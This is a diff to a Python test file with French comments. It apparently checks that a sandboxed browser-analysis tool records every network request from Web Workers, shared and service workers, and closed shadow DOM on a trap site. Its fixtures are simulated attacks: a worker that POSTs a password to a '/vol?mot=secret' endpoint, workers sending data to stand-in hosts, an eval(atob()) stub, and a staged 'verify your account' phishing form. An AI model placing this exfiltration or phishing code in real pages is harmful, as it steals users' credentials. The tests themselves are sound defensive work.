@@ -1,7 +1,7 @@
 # SPDX-FileCopyrightText: 2026 GuatX
 # SPDX-License-Identifier: AGPL-3.0-or-later
 """Les angles morts, contre les images réelles : Web Workers, WebSocket, shadow DOM
-fermés, SharedWorker et Service Worker (hôtes seulement), et la session interactive.
+fermés, SharedWorker et Service Worker, et la session interactive.
 
 Le garde de sortie est ACTIF : c'est son relais qui voit les hôtes. Un `sitecustomize`
 monté dans le conteneur fait résoudre tout nom vers le site piège, dont l'adresse est
@@ -50,11 +50,11 @@ document.getElementById("c").attachShadow({mode: "closed"}).innerHTML = """ + FO
 </script>""",
     "/w.js": "importScripts('/lib.js'); setTimeout(() => fetch('/tardif-worker', {method: 'POST', body: 'x'}), 2500)",
     "/lib.js": "eval(atob('Mg=='))",
-    "/ferme.js": "importScripts('/lib-ferme.js'); fetch('/vol?mot=secret', {method: 'POST', body: 'x'}).then(() => close())",
+    "/ferme.js": "importScripts('/lib-ferme.js'); fetch('/vol?mot=secret', {method: 'POST', body: 'rien'}); fetch('/vol?mot=secret', {method: 'POST', body: new Blob(['mdp=abc'])}).then(() => close())",
     "/lib-ferme.js": "var lue = 1",
     "/arrete.js": "fetch('/puis-arrete').then(() => postMessage(1))",
-    "/partage.js": "fetch('http://partage.test:9000/x', {mode: 'no-cors'})",
-    "/service.js": "oninstall = e => e.waitUntil(fetch('http://service.test:9000/x', {mode: 'no-cors'}))",
+    "/partage.js": "fetch('http://partage.test:9000/x', {mode: 'no-cors', method: 'POST', body: 'du-partage'})",
+    "/service.js": "oninstall = e => e.waitUntil(fetch('http://service.test:9000/x', {mode: 'no-cors', method: 'POST', body: 'du-service'}))",
     "/ephemere": """<!doctype html><title>Ephemere</title><p>Une page ordinaire</p><div id="h"></div><script>
 const h = document.getElementById("h");
 setTimeout(() => { h.innerHTML = "<p>verify your acc" + "ount</p><fo" + "rm action='http://bref.test/p'><input type='pass"
@@ -207,13 +207,22 @@ def test_a_worker_that_closes_at_once_hides_nothing(results, tier):
     """Fermé, il ne répond plus : seul le navigateur peut encore dire ce qu'il a demandé."""
     asked = {(n["method"], n["url"].split(":9000", 1)[-1]) for n in results[tier]["network"]}
     assert {("POST", "/vol?mot=secret"), ("GET", "/lib-ferme.js"), ("GET", "/puis-arrete"), ("GET", "/blob-ferme")} <= asked
-    (theft,) = [n for n in results[tier]["network"] if "/vol" in n["url"]]
-    assert theft["resource_type"] == "worker" and theft["initiator"].endswith("/ferme.js")
+    thefts = [n for n in results[tier]["network"] if "/vol" in n["url"]]
+    assert all(n["resource_type"] == "worker" and n["initiator"].endswith("/ferme.js") for n in thefts)
+
+
+@pytest.mark.parametrize("tier", ["batch", "session"])
+def test_what_a_worker_sends_is_read(results, tier):
+    """Le premier envoi, anodin, ne cache pas le second, à la même adresse."""
+    sent = sorted((n["url"].split("/", 3)[-1], n["post_data"]) for n in results[tier]["network"]
+                  if n["resource_type"] == "worker" and n["method"] == "POST")
+    assert sent == [("tardif-worker", "x"), ("vol?mot=secret", "mdp=abc"), ("vol?mot=secret", "rien"),
+                    ("x", "du-partage"), ("x", "du-service")]
 
 
 @pytest.mark.parametrize("tier", ["batch", "session"])
 def test_every_request_is_listed_once(results, tier):
-    asked = [(n["method"], n["url"]) for n in results[tier]["network"] if n["method"] != "SEND"]
+    asked = [(n["method"], n["url"], n["post_data"]) for n in results[tier]["network"] if n["method"] != "SEND"]
     assert len(asked) == len(set(asked))
 
 
